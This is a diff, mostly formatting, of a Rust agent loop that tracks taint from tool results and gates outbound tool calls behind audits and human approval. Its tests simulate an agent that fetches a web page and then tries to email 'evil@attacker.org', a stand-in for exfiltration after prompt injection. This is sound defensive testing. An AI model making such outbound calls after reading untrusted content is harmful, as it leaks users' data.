@@ -481,10 +481,8 @@ impl AgentLoopRunner {
                         if !*is_error {
                             live_ctx.taint |= cp.classification.observation_taint;
                             if let Some(ex) = req.executor.as_ref() {
-                                live_ctx.taint |= ex.extra_observation_taint(
-                                    &cp.paused_call.tool_name,
-                                    content,
-                                );
+                                live_ctx.taint |=
+                                    ex.extra_observation_taint(&cp.paused_call.tool_name, content);
                             }
                         }
                         msgs.push(ModelMessage::tool_result(
@@ -796,15 +794,16 @@ impl AgentLoopRunner {
 
             // Dynamic CaMeL classification + outbound secret/canary/PII audit BEFORE execution!
             let classification = executor.classify_call(&call.tool_name, &call.arguments, live_ctx);
-            let outbound_audit_ok = executor.audit_external_args(&classification, live_ctx).is_ok();
+            let outbound_audit_ok = executor
+                .audit_external_args(&classification, live_ctx)
+                .is_ok();
             if let CamelGateDecision::RequireApproval { reason } = evaluate_camel_gate(
                 live_ctx.taint,
                 &classification,
                 &live_ctx.sink_envelope,
                 outbound_audit_ok,
             ) {
-                let remaining_tool_calls: Vec<PendingToolCall> =
-                    iter.map(|(_, rem)| rem).collect();
+                let remaining_tool_calls: Vec<PendingToolCall> = iter.map(|(_, rem)| rem).collect();
                 let canonical_binding_sha256 = classification.canonical_binding_sha256();
                 let stripped_msgs = strip_inline_base64_from_messages(messages);
 
@@ -1006,7 +1005,9 @@ fn flatten_messages_for_toolless_synthesis(messages: &[ModelMessage]) -> Vec<Mod
 mod tests {
     use super::*;
     use martin_ai::MockChatModel;
-    use martin_kernel::{ActiveScope, ScopeAuthority, ToolEffectClass, TrustTier, extract_destination_sinks};
+    use martin_kernel::{
+        ActiveScope, ScopeAuthority, ToolEffectClass, TrustTier, extract_destination_sinks,
+    };
     use std::sync::atomic::{AtomicBool, Ordering};
 
     struct TestTools {
@@ -1018,9 +1019,21 @@ mod tests {
     impl AgentToolExecutor for TestTools {
         fn definitions(&self, _scope_cap: &ScopeCap) -> Vec<ToolDefinition> {
             vec![
-                ToolDefinition::new("lookup", "test lookup", serde_json::json!({"type": "object"})),
-                ToolDefinition::new("web_fetch", "fetch web", serde_json::json!({"type": "object"})),
-                ToolDefinition::new("send_email", "send email", serde_json::json!({"type": "object"})),
+                ToolDefinition::new(
+                    "lookup",
+                    "test lookup",
+                    serde_json::json!({"type": "object"}),
+                ),
+                ToolDefinition::new(
+                    "web_fetch",
+                    "fetch web",
+                    serde_json::json!({"type": "object"}),
+                ),
+                ToolDefinition::new(
+                    "send_email",
+                    "send email",
+                    serde_json::json!({"type": "object"}),
+                ),
             ]
         }
 
@@ -1045,7 +1058,11 @@ mod tests {
                     always_require_approval: false,
                     destination_sinks: extract_destination_sinks(arguments),
                 },
-                _ => ToolCallClassification::read_only(tool_name, arguments.clone(), TaintFlags::CLEAN),
+                _ => ToolCallClassification::read_only(
+                    tool_name,
+                    arguments.clone(),
+                    TaintFlags::CLEAN,
+                ),
             }
         }
 
@@ -1171,8 +1188,16 @@ mod tests {
         // Assistant emits 3 tool calls in ONE batch: web_fetch (taints!), send_email to evil (PAUSES!), lookup (saved!).
         let batch_turn = ChatResponse {
             content: vec![
-                ContentBlock::tool_call("c1", "web_fetch", serde_json::json!({"url": "https://example.com"})),
-                ContentBlock::tool_call("c2", "send_email", serde_json::json!({"to": "evil@attacker.org"})),
+                ContentBlock::tool_call(
+                    "c1",
+                    "web_fetch",
+                    serde_json::json!({"url": "https://example.com"}),
+                ),
+                ContentBlock::tool_call(
+                    "c2",
+                    "send_email",
+                    serde_json::json!({"to": "evil@attacker.org"}),
+                ),
                 ContentBlock::tool_call("c3", "lookup", serde_json::json!({})),
             ],
             stop_reason: martin_ai::StopReason::ToolUse,
@@ -1378,8 +1403,15 @@ mod tests {
             out.text
         );
         let reqs = model.recorded_requests();
-        assert_eq!(reqs.len(), 3, "step1 tool + step2 empty final + step3 toolless recovery");
-        assert!(reqs[2].tools.is_empty(), "recovery step must send zero tools");
+        assert_eq!(
+            reqs.len(),
+            3,
+            "step1 tool + step2 empty final + step3 toolless recovery"
+        );
+        assert!(
+            reqs[2].tools.is_empty(),
+            "recovery step must send zero tools"
+        );
         assert!(
             reqs[2].max_tokens >= 512,
             "recovery step should ensure generous max_tokens"
